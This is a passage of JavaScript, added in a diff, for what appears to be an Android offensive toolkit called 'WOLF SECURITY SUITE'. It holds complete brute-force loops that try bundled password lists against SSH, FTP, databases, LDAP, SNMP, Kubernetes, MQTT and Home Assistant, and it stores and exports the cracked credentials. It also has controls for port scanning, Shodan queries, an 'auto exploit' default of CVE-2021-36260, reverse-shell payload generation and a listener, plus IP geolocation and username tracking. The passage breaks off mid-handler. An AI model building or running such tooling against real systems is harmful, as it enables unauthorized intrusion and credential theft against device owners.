+          window.TrackerBridge.addLocation(r.lat, r.lon);
+        }
+      } catch (e) { toast("Location error", "bad"); }
+    });
+
+    $("#btnTrackStats")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.TrackerBridge.getTrackStats());
+        $("#trackResult").innerHTML = `
+          <div class="result">
+            <div class="title">📊 STATS</div>
+            <div class="kv">
+              <dt>Tracking</dt><dd>${r.tracking}</dd>
+              <dt>Locations</dt><dd>${r.locations_count}</dd>
+              <dt>Distance</dt><dd>${r.distance_meters.toFixed(0)}m</dd>
+              <dt>Duration</dt><dd>${r.duration_seconds}s</dd>
+            </div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnExportGPX")?.addEventListener("click", () => {
+      try {
+        const gpx = window.TrackerBridge.exportGPX();
+        const blob = new Blob([gpx], { type: "application/gpx+xml" });
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = "wolf-track-" + Date.now() + ".gpx";
+        a.click();
+        toast("GPX exported", "ok");
+      } catch (e) {}
+    });
+
+    $("#btnIpGeo")?.addEventListener("click", () => {
+      const ip = $("#ipGeoInput").value.trim();
+      try {
+        const r = JSON.parse(window.TrackerBridge.getIpGeolocation(ip));
+        if (r.success) {
+          $("#ipGeoResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">🌍 ${ip}</div>
+              <div class="kv">
+                <dt>Country</dt><dd>${r.country}</dd>
+                <dt>City</dt><dd>${r.city}</dd>
+                <dt>ISP</dt><dd>${r.isp}</dd>
+                <dt>Lat/Lon</dt><dd>${r.lat.toFixed(4)}, ${r.lon.toFixed(4)}</dd>
+              </div>
+            </div>`;
+        } else {
+          $("#ipGeoResult").innerHTML = `<div class="result bad"><div class="title">❌ Error</div></div>`;
+        }
+      } catch (e) { toast("Error", "bad"); }
+    });
+
+    $("#btnUsernameSearch")?.addEventListener("click", () => {
+      const u = $("#usernameInput").value.trim();
+      try {
+        const r = JSON.parse(window.TrackerBridge.usernameSearch(u));
+        if (r.success) {
+          $("#usernameResult").innerHTML = r.results.map(x => `
+            <div style="padding:6px 10px;border:1px solid ${x.found ? 'var(--ok)' : 'var(--border2)'};
+              border-radius:6px;margin-bottom:4px;background:${x.found ? 'rgba(0,255,100,.1)' : 'var(--glass-sm)'}">
+              <span style="color:${x.found ? 'var(--ok)' : 'var(--muted)'};font-family:var(--mono);font-size:.7rem">
+                ${x.found ? '✅' : '❌'} ${x.site}: ${x.url}
+              </span>
+            </div>
+          `).join("");
+        }
+      } catch (e) {}
+    });
+  }
+
+  // ============ GENERIC MODULE ============
+  function setupGenericModule(mod) {
+    const id = mod.id;
+    $(`#btnScan${cap(id)}`)?.addEventListener("click", () => {
+      const subnet = $(`#${id}Subnet`).value.trim();
+      const timeout = parseInt($(`#${id}Timeout`).value || "300", 10);
+      const btn = $(`#btnScan${cap(id)}`);
+      btn.disabled = true;
+      btn.innerHTML = '<div class="spinner"></div> SCANNING';
+      setTimeout(() => {
+        try {
+          const portsCsv = (mod.ports || [80]).join(",");
+          const raw = window.ServicesBridge.scanGeneric(subnet, portsCsv, timeout);
+          const list = JSON.parse(raw);
+          renderGenericList(id, list, mod);
+          $(`#${id}ScanHint`).textContent = list.length + " found";
+        } catch (e) { $(`#${id}ScanHint`).textContent = "Error: " + e.message; }
+        finally { btn.disabled = false; btn.innerHTML = "📡 SCAN"; }
+      }, 50);
+    });
+    $(`#btn${cap(id)}Test`)?.addEventListener("click", () => runGenericAttack(mod));
+    $(`#btn${cap(id)}Stop`)?.addEventListener("click", () => { mod._stop = true; });
+  }
+
+  function renderGenericList(id, list, mod) {
+    const listEl = $(`#${id}List`);
+    if (!listEl) return;
+    if (!list.length) {
+      listEl.innerHTML = '<div class="empty">Nothing found</div>';
+      return;
+    }
+    listEl.innerHTML = "";
+    for (const d of list) {
+      const el = document.createElement("div");
+      el.className = "net";
+      const ports = (d.ports || []).join(",");
+      el.innerHTML = `
+        <div class="info">
+          <div class="ssid">${escapeHtml(d.ip)}:${d.port || ports.split(",")[0]}</div>
+          <div class="meta">Ports: ${ports}</div>
+        </div>`;
+      el.addEventListener("click", () => {
+        mod._selected = d;
+        $(`#${id}TestCard`).style.display = "block";
+        $(`#${id}TargetInfo`).textContent = `${d.ip}:${d.port}`;
+        $(`#${id}ResultBox`).style.display = "none";
+      });
+      listEl.appendChild(el);
+    }
+  }
+
+  async function runGenericAttack(mod) {
+    if (!mod._selected) return toast("Select target", "bad");
+    if (mod._running) return;
+    const id = mod.id;
+    const users = ($(`#${id}Users`)?.value || "admin,root,user").split(",");
+    const limit = parseInt($(`#${id}Limit`)?.value || "10000", 10);
+    const timeout = parseInt($(`#${id}TimeoutTest`)?.value || "1000", 10);
+    mod._running = true;
+    mod._stop = false;
+    $(`#btn${cap(id)}Test`).disabled = true;
+    $(`#btn${cap(id)}Stop`).disabled = false;
+    const pws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets(mod.type)).slice(0, limit);
+    let found = null, tried = 0;
+    const port = mod._selected.port || (mod._selected.ports || [80])[0];
+
+    if (mod.test === "noauth") {
+      const r = JSON.parse(window.ServicesBridge.testNoAuth(mod._selected.ip, port, mod.type, 2000));
+      mod._running = false;
+      $(`#btn${cap(id)}Test`).disabled = false;
+      $(`#btn${cap(id)}Stop`).disabled = true;
+      const rb = $(`#${id}ResultBox`);
+      rb.style.display = "block";
+      if (r.success) {
+        rb.innerHTML = `
+          <div class="result ok">
+            <div class="title">💀 ${mod.title} NO-AUTH EXPOSED!</div>
+            <div class="hint" style="color:var(--neon)">No auth required</div>
+            <div class="terminal-scroll" style="margin-top:8px">${escapeHtml(r.data)}</div>
+          </div>`;
+        saveReport({ type: mod.title, ip: mod._selected.ip, user: "", password: "NO AUTH" });
+        saveCredential(mod.title, mod._selected.ip, "NO AUTH");
+        toast("EXPOSED!", "ok");
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ Protected</div></div>`;
+      }
+      return;
+    }
+
+    if (mod.test === "snmp") {
+      for (const c of pws) {
+        if (mod._stop) break;
+        tried++;
+        try {
+          const r = JSON.parse(window.ServicesBridge.testSnmp(mod._selected.ip, c, timeout));
+          if (r.success) { found = { user: "", password: c }; break; }
+        } catch (e) {}
+        if (tried % 50 === 0) await sleep(5);
+      }
+      mod._running = false;
+      $(`#btn${cap(id)}Test`).disabled = false;
+      $(`#btn${cap(id)}Stop`).disabled = true;
+      const rb = $(`#${id}ResultBox`);
+      rb.style.display = "block";
+      if (found) {
+        rb.innerHTML = `<div class="result ok"><div class="title">✅ SNMP FOUND</div><div class="pw">${escapeHtml(found.password)}</div></div>`;
+        saveReport({ type: "SNMP", ip: mod._selected.ip, user: "", password: found.password });
+        saveCredential("SNMP", mod._selected.ip, found.password);
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ Not found</div></div>`;
+      }
+      return;
+    }
+
+    if (mod.test === "ldap") {
+      for (const u of users) {
+        if (found || mod._stop) break;
+        for (const pw of pws) {
+          if (mod._stop) break;
+          tried++;
+          try {
+            const r = JSON.parse(window.ServicesBridge.testLdap(mod._selected.ip, port, u.trim(), pw, timeout));
+            if (r.success) { found = { user: u.trim(), password: pw }; break; }
+          } catch (e) {}
+          if (tried % 50 === 0) await sleep(5);
+        }
+      }
+      mod._running = false;
+      $(`#btn${cap(id)}Test`).disabled = false;
+      $(`#btn${cap(id)}Stop`).disabled = true;
+      const rb = $(`#${id}ResultBox`);
+      rb.style.display = "block";
+      if (found) {
+        rb.innerHTML = `<div class="result ok"><div class="title">✅ LDAP HACKED</div><div class="kv"><dt>User</dt><dd>${escapeHtml(found.user)}</dd><dt>Password</dt><dd>${escapeHtml(found.password)}</dd></div></div>`;
+        saveReport({ type: "LDAP", ip: mod._selected.ip, user: found.user, password: found.password });
+        saveCredential("LDAP", mod._selected.ip, found.password, found.user);
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ Not found</div></div>`;
+      }
+      return;
+    }
+
+    if (mod.test === "k8s") {
+      for (const t of pws) {
+        if (mod._stop) break;
+        tried++;
+        try {
+          const r = JSON.parse(window.ServicesBridge.testK8s(mod._selected.ip, port, t, timeout));
+          if (r.success) { found = { user: "", password: t }; break; }
+        } catch (e) {}
+        if (tried % 50 === 0) await sleep(5);
+      }
+      mod._running = false;
+      $(`#btn${cap(id)}Test`).disabled = false;
+      $(`#btn${cap(id)}Stop`).disabled = true;
+      const rb = $(`#${id}ResultBox`);
+      rb.style.display = "block";
+      if (found) {
+        rb.innerHTML = `<div class="result ok"><div class="title">✅ K8S HACKED</div><div class="terminal-scroll">${escapeHtml(found.password)}</div></div>`;
+        saveReport({ type: "K8s", ip: mod._selected.ip, user: "", password: found.password });
+        saveCredential("K8s", mod._selected.ip, found.password);
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ Not found</div></div>`;
+      }
+      return;
+    }
+
+    if (mod.test === "ha") {
+      for (const u of users) {
+        if (found || mod._stop) break;
+        for (const pw of pws) {
+          if (mod._stop) break;
+          tried++;
+          try {
+            const r = JSON.parse(window.ServicesBridge.testHomeAssistant(mod._selected.ip, 8123, u.trim(), pw, timeout));
+            if (r.success) { found = { user: u.trim(), password: pw }; break; }
+          } catch (e) {}
+          if (tried % 50 === 0) await sleep(5);
+        }
+      }
+      mod._running = false;
+      $(`#btn${cap(id)}Test`).disabled = false;
+      $(`#btn${cap(id)}Stop`).disabled = true;
+      const rb = $(`#${id}ResultBox`);
+      rb.style.display = "block";
+      if (found) {
+        rb.innerHTML = `<div class="result ok"><div class="title">✅ HA HACKED</div><div class="kv"><dt>User</dt><dd>${escapeHtml(found.user)}</dd><dt>Password</dt><dd>${escapeHtml(found.password)}</dd></div></div>`;
+        saveReport({ type: "HomeAssistant", ip: mod._selected.ip, user: found.user, password: found.password });
+        saveCredential("HomeAssistant", mod._selected.ip, found.password, found.user);
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ Not found</div></div>`;
+      }
+      return;
+    }
+
+    for (const u of users) {
+      if (found || mod._stop) break;
+      for (const pw of pws) {
+        if (mod._stop) break;
+        tried++;
+        try {
+          let r;
+          const user = u.trim();
+          if (mod.test === "ssh") r = JSON.parse(window.ServicesBridge.testSsh(mod._selected.ip, port, user, pw, timeout));
+          else if (mod.test === "ftp") r = JSON.parse(window.ServicesBridge.testFtp(mod._selected.ip, port, user, pw, timeout));
+          else if (mod.test === "db") r = JSON.parse(window.ServicesBridge.testDatabase(mod._selected.ip, port, user, pw, timeout));
+          else if (mod.test === "mqtt") r = JSON.parse(window.ServicesBridge.testMqtt(mod._selected.ip, port, user, pw, timeout));
+          else r = JSON.parse(window.ServicesBridge.testHttpAuth(mod._selected.ip, port, "/", user, pw, timeout));
+          if (r.success) { found = { user, password: pw }; break; }
+        } catch (e) {}
+        if (tried % 50 === 0) await sleep(5);
+      }
+    }
+    mod._running = false;
+    $(`#btn${cap(id)}Test`).disabled = false;
+    $(`#btn${cap(id)}Stop`).disabled = true;
+    const rb = $(`#${id}ResultBox`);
+    rb.style.display = "block";
+    if (found) {
+      rb.innerHTML = `
+        <div class="result ok">
+          <div class="title">✅ ${mod.title} HACKED</div>
+          <div class="kv">
+            <dt>IP</dt><dd>${mod._selected.ip}:${port}</dd>
+            <dt>User</dt><dd>${escapeHtml(found.user)}</dd>
+            <dt>Password</dt><dd style="color:var(--neon);font-weight:700">${escapeHtml(found.password)}</dd>
+          </div>
+        </div>`;
+      saveReport({ type: mod.title, ip: mod._selected.ip, user: found.user, password: found.password });
+      saveCredential(mod.title, mod._selected.ip, found.password, found.user);
+      toast("HACKED!", "ok");
+    } else {
+      rb.innerHTML = `<div class="result bad"><div class="title">❌ NOT FOUND</div><div class="hint">Tried ${tried}</div></div>`;
+    }
+  }
+
+  // ============ REPORTS ============
+  function loadReports() {
+    try { return JSON.parse(localStorage.getItem("wolf_reports") || "[]"); }
+    catch (e) { return []; }
+  }
+
+  function saveReport(r) {
+    const reports = loadReports();
+    reports.push({ ...r, ts: Date.now() });
+    localStorage.setItem("wolf_reports", JSON.stringify(reports));
+    renderReports();
+  }
+
+  function renderReports() {
+    const reports = loadReports();
+    const list = $("#reportsList");
+    if (!list) return;
+    if (!reports.length) {
+      list.innerHTML = '<div class="empty">No credentials yet</div>';
+      return;
+    }
+    list.innerHTML = reports.slice().reverse().map(r => `
+      <div class="report-item">
+        <div class="head">
+          <b>${escapeHtml(r.type || "Unknown")}</b>
+          <span style="color:var(--muted);font-size:.65rem">${new Date(r.ts).toLocaleString("fa-IR")}</span>
+        </div>
+        <div>IP: <b style="color:var(--neon)">${escapeHtml(r.ip || "")}</b></div>
+        ${r.user ? `<div>User: ${escapeHtml(r.user)}</div>` : ""}
+        ${r.password ? `<div>Password: <span class="pw-found">${escapeHtml(r.password)}</span></div>` : ""}
+      </div>
+    `).join("");
+  }
+
+  // ============ SAVED CREDENTIALS ============
+  function loadCredentials() {
+    try { return JSON.parse(localStorage.getItem("wolf_credentials") || "{}"); }
+    catch (e) { return {}; }
+  }
+
+  function saveCredential(type, ip, password, user = "") {
+    const creds = loadCredentials();
+    const key = `${type}::${ip}`;
+    creds[key] = { type, ip, user, password, ts: Date.now() };
+    localStorage.setItem("wolf_credentials", JSON.stringify(creds));
+    renderCredentials();
+  }
+
+  function renderCredentials() {
+    const creds = loadCredentials();
+    const entries = Object.values(creds);
+    const box = $("#savedCreds");
+    if (!box) return;
+    if (!entries.length) {
+      box.innerHTML = '<div class="empty">No saved credentials</div>';
+      return;
+    }
+    box.innerHTML = entries.map(c => `
+      <div class="report-item">
+        <div class="head"><b>${escapeHtml(c.type)}</b></div>
+        <div>${escapeHtml(c.ip)}</div>
+        <div>Password: <span class="pw-found">${escapeHtml(c.password)}</span></div>
+      </div>
+    `).join("");
+  }
+
+  // ============ SETTINGS ============
+  function loadSettings() {
+    const s = JSON.parse(localStorage.getItem("wolf_settings") || "{}");
+    if (s.timeout) $("#optTimeout").value = s.timeout;
+    if (s.limit) $("#optLimit").value = s.limit;
+    if (s.parallel) $("#optParallel").value = s.parallel;
+    if (s.smart) $("#optSmart").value = s.smart;
+    if (s.radius) $("#optRadius")?.value = s.radius;
+    if (s.aiKey) $("#aiKey").value = s.aiKey;
+    if (s.aiUrl) $("#aiUrl").value = s.aiUrl;
+    if (s.aiModel) $("#aiModel").value = s.aiModel;
+  }
+
+  function saveSettings() {
+    const s = {
+      timeout: $("#optTimeout").value,
+      limit: $("#optLimit").value,
+      parallel: $("#optParallel").value,
+      smart: $("#optSmart").value,
+      radius: $("#optRadius")?.value,
+      aiKey: $("#aiKey")?.value,
+      aiUrl: $("#aiUrl")?.value,
+      aiModel: $("#aiModel")?.value
+    };
+    localStorage.setItem("wolf_settings", JSON.stringify(s));
+    toast("Settings saved", "ok");
+  }
+
+  // ============ EXPORT ============
+  function exportReportsJson() {
+    const reports = loadReports();
+    if (!reports.length) return toast("No reports", "bad");
+    const blob = new Blob([JSON.stringify(reports, null, 2)], { type: "application/json" });
+    const a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "wolf-reports-" + Date.now() + ".json";
+    a.click();
+    toast("JSON exported", "ok");
+  }
+
+  function exportReportsCsv() {
+    const reports = loadReports();
+    if (!reports.length) return toast("No reports", "bad");
+    const header = "type,ip,user,password,timestamp\n";
+    const rows = reports.map(r =>
+      [csv(r.type), csv(r.ip), csv(r.user), csv(r.password), new Date(r.ts).toISOString()].join(",")
+    ).join("\n");
+    const blob = new Blob([header + rows], { type: "text/csv" });
+    const a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "wolf-reports-" + Date.now() + ".csv";
+    a.click();
+    toast("CSV exported", "ok");
+  }
+
+  function csv(v) {
+    v = String(v || "");
+    if (/[",\n]/.test(v)) return '"' + v.replace(/"/g, '""') + '"';
+    return v;
+  }
+
+  // ============ EXPOSE FOR PART B-2 ============
+  window.__wolf = {
+    $, $$, sleep, escapeHtml, toast, log, initMatrix,
+    MODULES, renderModuleGrid, getIconSvg, buildPanel,
+    buildGenericPanel, setupGenericModule, renderGenericList, runGenericAttack,
+    loadReports, saveReport, renderReports,
+    loadCredentials, saveCredential, renderCredentials,
+    loadSettings, saveSettings, exportReportsJson, exportReportsCsv
+  };
+
+  // Initialization will run in Part B-2
+  window.__wolfReady = true;
+})();
+</script>
+  <script>
+/* ═══════════════════════════════════════════════════════════════
+   WOLF SECURITY SUITE v12 — JAVASCRIPT (Part B-2)
+   New Panels: Remote, WebSecurity, OSINT, Lock, NetworkMap, Monitoring, Backup, Exploit, Pivot, AI, Automation
+   ═══════════════════════════════════════════════════════════════ */
+(function() {
+  "use strict";
+
+  if (!window.__wolf || !window.__wolfReady) {
+    console.error("WOLF Part B-1 not loaded");
+    return;
+  }
+
+  const {
+    $, $$, sleep, escapeHtml, toast, log, initMatrix,
+    MODULES, renderModuleGrid, getIconSvg,
+    loadReports, renderReports, renderCredentials,
+    loadSettings, saveSettings, exportReportsJson, exportReportsCsv
+  } = window.__wolf;
+
+  // ============ Helper: build simple panel ============
+  function buildSimplePanel(modId, contentHtml, setupFn) {
+    const mod = MODULES.find(m => m.id === modId);
+    if (!mod) return document.createElement("div");
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-" + modId;
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ${mod.icon}">${getIconSvg(mod.id)}</div>
+            ${mod.title}
+          </h1>
+          <span class="badge">ONLINE</span>
+        </header>
+        ${contentHtml}
+      </div>`;
+    if (setupFn) setTimeout(setupFn, 50);
+    return div;
+  }
+
+  // ============ REMOTE ELITE PANEL ============
+  function buildRemotePanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> TARGET</h2>
+        <div class="row">
+          <label style="flex:2"><span class="hint">IP Public</span>
+            <input id="remoteIp" placeholder="203.0.113.50" value="" style="width:100%"></label>
+          <label style="max-width:120px"><span class="hint">Timeout</span>
+            <input id="remoteTimeout" type="number" value="3000" style="width:100%"></label>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnRemotePing" class="ghost">⚡ PING</button>
+          <button id="btnRemoteFullScan" class="ok">🔍 FULL SCAN</button>
+          <button id="btnRemoteBanner" class="ghost">📋 BANNER</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnRemoteOS" class="ghost">🖥 OS DETECT</button>
+          <button id="btnRemoteSSL" class="ghost">🔒 SSL ANALYSIS</button>
+          <button id="btnRemoteVendor" class="ghost">🏷 VENDOR</button>
+        </div>
+        <div id="remoteScanResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">2</span> CRACK</h2>
+        <div class="row">
+          <label style="flex:1"><span class="hint">Usernames</span>
+            <input id="remoteUsers" value="admin,root,user,guest" style="width:100%"></label>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <label style="flex:1;min-width:100px"><span class="hint">Max PWs</span>
+            <input id="remoteLimit" type="number" value="10000" style="width:100%"></label>
+          <label style="flex:1;min-width:100px"><span class="hint">Workers</span>
+            <input id="remoteWorkers" type="number" value="10" min="1" max="30" style="width:100%"></label>
+        </div>
+        <button id="btnRemoteCrack" class="danger" style="margin-top:8px;width:100%">🔓 CRACK</button>
+        <div id="remoteCrackResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">3</span> INTELLIGENCE</h2>
+        <div class="row">
+          <input id="remoteShodanQuery" placeholder="Billboard country:IR" style="flex:2">
+          <button id="btnRemoteShodan" class="ghost">🔍 SHODAN</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <input id="remoteCveVendor" placeholder="Hikvision" style="flex:1">
+          <input id="remoteCveProduct" placeholder="Camera" style="flex:1">
+          <button id="btnRemoteCVE" class="ghost">🔎 CVE</button>
+        </div>
+        <button id="btnRemoteReputation" class="ghost" style="margin-top:8px;width:100%">🛡 IP REPUTATION</button>
+        <div id="remoteIntelResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">4</span> EXPLOIT & PIVOT</h2>
+        <div class="row">
+          <input id="remoteCveId" placeholder="CVE-2021-36260" style="flex:1">
+          <button id="btnRemoteAutoExploit" class="danger">💥 AUTO EXPLOIT</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <label style="flex:1"><span class="hint">LHOST</span>
+            <input id="remoteLhost" placeholder="192.168.1.10" value="192.168.1.10" style="width:100%"></label>
+          <label style="flex:1"><span class="hint">LPORT</span>
+            <input id="remoteLport" type="number" value="4444" style="width:100%"></label>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnRemotePayload" class="ghost">📦 PAYLOAD</button>
+          <button id="btnRemoteShell" class="danger">🐚 REVERSE SHELL</button>
+          <button id="btnRemotePivot" class="ghost">🔗 PIVOT</button>
+        </div>
+        <div id="remoteExploitResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("remote", html, setupRemoteModule);
+  }
+
+  function setupRemoteModule() {
+    const getIp = () => $("#remoteIp").value.trim();
+    const getTimeout = () => parseInt($("#remoteTimeout").value || "3000", 10);
+    
+    $("#btnRemotePing")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      $("#remoteScanResult").innerHTML = '<div class="spinner"></div> Pinging...';
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.ping(ip, getTimeout()));
+        $("#remoteScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">✅ REACHABLE</div><div class="hint">${r.latency_ms}ms</div></div>`
+          : `<div class="result bad"><div class="title">❌ NOT REACHABLE</div></div>`;
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteFullScan")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      $("#remoteScanResult").innerHTML = '<div class="spinner"></div> Scanning 65535 ports...';
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.fullPortScan(ip, 200));
+        if (r.success) {
+          const ports = r.ports || [];
+          $("#remoteScanResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ PORT SCAN COMPLETE</div>
+              <div class="hint">Found ${r.count} open ports</div>
+              <div class="terminal-scroll" style="margin-top:8px">${ports.join(", ")}</div>
+            </div>`;
+        } else {
+          $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteBanner")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.grabBanner(ip, 80, getTimeout()));
+        $("#remoteScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">📋 BANNER</div><div class="terminal-scroll">${escapeHtml(r.banner)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteOS")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.detectOS(ip, getTimeout()));
+        $("#remoteScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🖥 OS</div><div class="hint">${escapeHtml(r.os)}</div><div class="hint">Server: ${escapeHtml(r.server_header)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteSSL")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.sslAnalysis(ip, 443, getTimeout()));
+        $("#remoteScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔒 SSL</div><div class="kv"><dt>Subject</dt><dd>${escapeHtml(r.subject)}</dd><dt>Issuer</dt><dd>${escapeHtml(r.issuer)}</dd></div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteVendor")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.detectVendor(ip, getTimeout()));
+        $("#remoteScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🏷 VENDOR</div><div class="hint">${escapeHtml(r.vendor || "Unknown")}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) { $("#remoteScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteCrack")?.addEventListener("click", async () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      const users = $("#remoteUsers").value.trim();
+      const limit = parseInt($("#remoteLimit").value || "10000", 10);
+      const workers = parseInt($("#remoteWorkers").value || "10", 10);
+      $("#remoteCrackResult").innerHTML = '<div class="spinner"></div> Cracking...';
+      try {
+        const pws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets("remote")).slice(0, limit);
+        const r = JSON.parse(window.RemoteEliteBridge.crackParallel(ip, 80, users, JSON.stringify(pws), workers, 1000));
+        if (r.length > 0) {
+          const f = r[0];
+          $("#remoteCrackResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ CRACKED</div>
+              <div class="kv"><dt>User</dt><dd>${escapeHtml(f.username)}</dd><dt>Password</dt><dd style="color:var(--neon)">${escapeHtml(f.password)}</dd></div>
+            </div>`;
+          window.__wolf.saveReport({ type: "Remote", ip, user: f.username, password: f.password });
+          window.__wolf.saveCredential("Remote", ip, f.password, f.username);
+          toast("CRACKED!", "ok");
+        } else {
+          $("#remoteCrackResult").innerHTML = `<div class="result bad"><div class="title">❌ Not found</div></div>`;
+        }
+      } catch (e) { $("#remoteCrackResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteShodan")?.addEventListener("click", () => {
+      const q = $("#remoteShodanQuery").value.trim();
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.shodanSearch(q));
+        $("#remoteIntelResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔍 SHODAN</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error || "API key required"}</div></div>`;
+      } catch (e) { $("#remoteIntelResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteCVE")?.addEventListener("click", () => {
+      const v = $("#remoteCveVendor").value.trim();
+      const p = $("#remoteCveProduct").value.trim();
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.cveLookup(v, p));
+        $("#remoteIntelResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔎 CVE</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) { $("#remoteIntelResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnRemoteReputation")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.checkIpReputation(ip));
+        $("#remoteIntelResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🛡 REPUTATION</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRemoteAutoExploit")?.addEventListener("click", () => {
+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      const cve = $("#remoteCveId").value.trim();
+      try {
+        const r = JSON.parse(window.ExploitBridge.autoExploit(ip, cve));
+        $("#remoteExploitResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">💥 EXPLOIT ATTEMPTED</div><div class="hint">${escapeHtml(r.note || "")}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRemotePayload")?.addEventListener("click", () => {
+      const lhost = $("#remoteLhost").value.trim();
+      const lport = parseInt($("#remoteLport").value || "4444", 10);
+      try {
+        const r = JSON.parse(window.ExploitBridge.generatePayload("reverse_shell", lhost, lport));
+        $("#remoteExploitResult").innerHTML = `<div class="result ok"><div class="title">📦 PAYLOAD</div><div class="terminal-scroll">${escapeHtml(r.payload)}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRemoteShell")?.addEventListener("click", () => {
+      const port = parseInt($("#remoteLport").value || "4444", 10);
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.reverseShellListener(port));
+        $("#remoteExploitResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🐚 LISTENING</div><div class="hint">Port ${r.listening}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRemotePivot")?.addEventListener("click", () => {
